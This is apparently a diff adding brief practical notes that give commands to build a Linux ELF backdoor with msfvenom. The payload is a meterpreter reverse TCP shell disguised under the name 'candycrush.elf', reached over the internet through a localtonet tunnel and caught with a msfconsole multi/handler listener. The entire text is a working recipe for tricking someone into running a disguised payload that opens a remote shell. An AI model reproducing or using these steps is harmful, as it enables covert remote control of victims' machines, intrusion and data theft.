@@ -1,0 +1,17 @@
+Practical 1:
+Steps to create elf (executable Linux format) backdoor for Linux OS using msfvenom in wan level
+
+In terminal 1:
+cd Downloads
+./localtonet authtoken [authentication key]
+
+In terminal 2:
+sudo msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=[localtonetdns address] LPORT=[locatonetport] --platform linux -f elf -o candycrush.elf
+
+sudo msfconsole
+use exploit/multi/handler
+set payload linux/x64/meterpreter/reverse_tcp
+ifconfig lo
+set LHOST 127.0.0.1
+set LPORT 2222
+exploit
